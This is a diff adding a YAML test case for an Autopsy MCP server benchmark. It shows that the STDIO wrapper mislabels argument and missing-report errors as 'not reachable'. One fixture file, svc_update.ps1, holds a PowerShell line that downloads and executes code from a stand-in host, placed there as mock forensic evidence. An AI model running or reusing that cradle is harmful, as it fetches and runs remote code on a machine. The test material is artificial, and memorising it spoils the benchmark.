@@ -1,0 +1,77 @@
+# Matrix case P4103-002: the STDIO wrapper (Tools/autopsy-mcp-stdio/
+# autopsy-mcp-stdio.js 266-276, 312-333) turns every failure of a tool call,
+# including a JSON-RPC error the Java handler returns for a bad argument or a
+# missing object, into the text "Autopsy is not reachable: ..." and drops the
+# error code. Autopsy is running with the case open the whole time.
+case_id: P4103-002
+problem: P4103
+server: autopsy
+variant: autopsy-cb3dacd
+commit: cb3dacdcad67abe7cf863c74f10dcdb8e25a5c21
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "형식이 맞지 않는 시간 값이나 없는 보고서 번호를 주는 일은 조사 중에 흔하다. 그때마다 이 문구가 붙는다."
+coverage: full
+summary: "A time value the handler cannot parse and a report ID that does not exist both come back as \"Autopsy is not reachable: Autopsy MCP error: ...\", while get_server_status in between answers that the server is running with the case open."
+summary_ko: "인자 오류와 없는 보고서 오류가 모두 \"Autopsy is not reachable\"로 왔다. 바로 사이에 부른 상태 확인은 서버가 정상이라고 답한다."
+symptom_ko: "시간 값을 파싱하지 못한 오류와 없는 보고서 번호 오류가 모두 \"Autopsy is not reachable: Autopsy MCP error: ...\"로 온다. 오류 코드도 빠진다. 그 사이에 부른 `get_server_status`는 서버가 돌고 있고 사건이 열려 있다고 답한다."
+expected_ko: "연결 실패와 도구 오류를 나눠 알려야 한다. 도구 오류라면 \"not reachable\"을 붙이지 않고 원래 오류와 코드를 그대로 전해야 한다."
+impact_ko: "모델은 인자를 고치면 될 일을 Autopsy가 꺼진 것으로 볼 수 있다. 분석가에게 Autopsy를 다시 켜라고 하거나 조사를 멈출 수 있다."
+setup_ko: "파일 세 개를 담은 FAT 디스크 이미지로 사건을 만들어 열어 두었다. 보고서는 없다."
+fixture:
+  - path: files/Users/alice/Documents/meeting_notes.txt
+    mtime: "2012-03-02T10:30:00Z"
+    text: "Q1 vendor meeting - wire transfer approved by J. Kim\n"
+  - path: files/Users/alice/Documents/plan.txt
+    mtime: "2012-03-01T16:00:00Z"
+    text: "migration plan draft\n"
+  - path: files/Windows/Temp/svc_update.ps1
+    mtime: "2012-03-03T02:14:00Z"
+    text: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')\n"
+services:
+  # The case, made as Autopsy's add-image task makes it: the files under
+  # ${EVIDENCE}/files are copied (with their modification times) into a FAT
+  # image, and make-case.sh adds that image to a new case database
+  # ${EVIDENCE}/autopsy.db, which the server opens. No ingest modules run.
+  # The service then only holds port 18990, so the server starts after the
+  # case is made.
+  - name: make-case.sh
+    args: ["${EVIDENCE}"]
+    ready_port: 18990
+    ready_timeout_s: 240
+    text: |
+      #!/bin/sh
+      set -eu
+      ev=$1
+      mkfs.fat -C -n EVIDENCE "$ev/disk.img" 32768 >/dev/null
+      # one entry at a time in name order, so the directory order is the same on every run
+      cd "$ev/files"
+      find . -mindepth 1 | LC_ALL=C sort | while IFS= read -r p; do
+          if [ -d "$p" ]; then mmd -i "$ev/disk.img" "::/${p#./}"; else mcopy -m -i "$ev/disk.img" "$p" "::/${p#./}"; fi
+      done
+      cd /
+      /opt/autopsy-bench/make-case.sh "$ev/autopsy.db" "$ev/disk.img" UTC >&2
+      exec python3 -c 'import socket
+      s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+      s.bind(("127.0.0.1", 18990)); s.listen()
+      while True: s.accept()[0].close()'
+steps:
+  - tool: query_files
+    note_ko: "인자 오류: 파싱할 수 없는 시간 값"
+    args: {modifiedAfter: "2012-03-02 10:00"}
+  - tool: get_server_status
+    note_ko: "비교: 서버 상태 확인"
+  - tool: get_report_content
+    note_ko: "없는 보고서 번호"
+    args: {objectId: 9999}
+expect:
+  - step: 1
+    note_ko: "인자 오류가 연결 실패 문구로 온다"
+    regex: "^Autopsy is not reachable: Autopsy MCP error: Text '2012-03-02 10:00' could not be parsed"
+  - step: 2
+    note_ko: "같은 때 서버는 돌고 있고 사건이 열려 있다"
+    regex: "\"status\": \"running\",\\s*\"caseOpen\": true"
+  - step: 3
+    note_ko: "없는 보고서도 연결 실패 문구로 온다"
+    regex: "^Autopsy is not reachable: Autopsy MCP error: No report found for id: 9999"
